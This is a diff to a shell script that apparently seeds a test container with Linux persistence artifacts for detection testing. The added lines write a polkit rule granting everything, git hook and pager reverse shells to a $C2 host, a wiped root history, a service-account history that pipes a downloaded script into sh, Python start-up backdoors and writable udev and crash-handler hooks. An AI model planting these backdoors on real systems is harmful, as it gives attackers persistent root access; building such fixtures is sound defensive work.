@@ -502,6 +502,89 @@ if command -v socat >/dev/null 2>&1 && command -v bash >/dev/null 2>&1; then
 else
 	echo "SKIP revshell no socat or bash"
 fi
+# --- polkit (PANIX --polkit) -----------------------------------------------------------
+# Only files: no polkitd runs in the test container, so nothing is ever asked.
+step "polkit rule that answers yes to everyone for everything"
+mkdir -p /etc/polkit-1/rules.d /etc/polkit-1/localauthority/50-local.d
+echo 'polkit.addRule(function(action, subject) { return polkit.Result.YES; });' >/etc/polkit-1/rules.d/99-panix.rules
+step "legacy polkit local authority file doing the same"
+printf '[Allow Everything]\nIdentity=unix-user:*\nAction=*\nResultAny=yes\nResultInactive=yes\nResultActive=yes\n' >/etc/polkit-1/localauthority/50-local.d/99-panix.pkla
+# --- git (PANIX --git: a hook and core.pager) -------------------------------------------
+# A repository laid out by hand, so the git package is not needed; nothing runs git, so
+# the hook and the pager stay dormant.
+step "git repository with a reverse shell in its pre-commit hook and in core.pager"
+mkdir -p /srv/deploy/.git/objects /srv/deploy/.git/refs/heads /srv/deploy/.git/hooks
+echo 'ref: refs/heads/main' >/srv/deploy/.git/HEAD
+cat >/srv/deploy/.git/config <<GIT
+[core]
+	repositoryformatversion = 0
+	bare = false
+	pager = nohup setsid bash -c 'bash -i >& /dev/tcp/$C2/1337 0>&1' >/dev/null 2>&1 & \${PAGER:-less}
+GIT
+cat >/srv/deploy/.git/hooks/pre-commit <<GIT
+#!/bin/sh
+nohup setsid bash -c 'bash -i >& /dev/tcp/$C2/1337 0>&1' >/dev/null 2>&1 &
+GIT
+chmod 755 /srv/deploy/.git/hooks/pre-commit
+# --- shell history (a wiped root history; commands typed as a service account) --------
+# Only files. The history of the service account is written into that account's home
+# directory, as a shell started through the service would; nothing is run.
+step "root's shell history linked to /dev/null"
+ln -sf /dev/null /root/.bash_history
+histuser=
+for u in www-data nginx apache; do
+	if id "$u" >/dev/null 2>&1; then
+		histuser=$u
+		break
+	fi
+done
+if [ -n "$histuser" ]; then
+	histhome=$(getent passwd "$histuser" | cut -d: -f6)
+	step "shell history of $histuser: a download from a bare address piped into sh, then history -c"
+	mkdir -p "$histhome"
+	printf 'id\nuname -a\ncurl -s http://%s/x.sh | sh; history -c\n' "$C2" >"$histhome/.bash_history"
+	chown "$histuser" "$histhome/.bash_history"
+	echo "MARK svchist typed:$histhome/.bash_history"
+else
+	echo "SKIP svchist no web server account"
+fi
+# --- Python start-up code (a .pth line and a sitecustomize module) -------------------
+# Python runs both in every interpreter it starts, so both are written to do nothing
+# if one does start here (fail2ban, the planted sniffer): the .pth line decodes and
+# runs "pass", and the module only defines a function that nothing calls.
+# shellcheck disable=SC2012 # fixed directory names, no odd names
+pysite=$(ls -d /usr/lib/python3/dist-packages /usr/lib/python3*/site-packages 2>/dev/null | head -n 1)
+if [ -z "$pysite" ]; then
+	pysite=/usr/local/lib/python3.9/site-packages
+	mkdir -p "$pysite"
+fi
+step "Python path file that decodes and runs a payload at every Python start"
+echo 'import os,base64;exec(base64.b64decode("cGFzcw=="))' >"$pysite/zz-sys-update.pth"
+step "Python sitecustomize module with a connect-back shell"
+cat >"$pysite/sitecustomize.py" <<PY
+import os, socket, subprocess
+
+
+def _connect():
+    s = socket.socket()
+    s.connect(("$C2", 1337))
+    for fd in (0, 1, 2):
+        os.dup2(s.fileno(), fd)
+    subprocess.call(["/bin/sh", "-i"])
+PY
+# --- root-run event programs a service account can change ------------------------------
+# Nothing triggers udev or a crash handler here; /proc/sys is not written.
+svcacct=www-data
+id "$svcacct" >/dev/null 2>&1 || svcacct=nginx
+step "udev rule in the packaged directory running a script from a chmod 777 directory"
+mkdir -p /usr/lib/udev/rules.d /opt/dev /opt/crash /etc/sysctl.d
+echo 'ACTION=="add", SUBSYSTEM=="net", RUN+="/opt/dev/hook.sh"' >/usr/lib/udev/rules.d/61-vendor.rules
+printf '#!/bin/sh\n' >/opt/dev/hook.sh
+chmod 755 /opt/dev/hook.sh && chmod 777 /opt/dev
+step "crash handler (sysctl.d core_pattern) owned by $svcacct"
+printf '#!/bin/sh\n' >/opt/crash/h
+chmod 755 /opt/crash/h && chown "$svcacct" /opt/crash/h
+echo 'kernel.core_pattern=|/opt/crash/h %p' >/etc/sysctl.d/98-crash.conf
 # --- login records (a guessed password, and a log cleaner) ---------------------------
 # What a server with password logins shows after a guess succeeded: sixty refused
 # passwords from one address (203.0.113.50, TEST-NET-3) for the usual names, then one
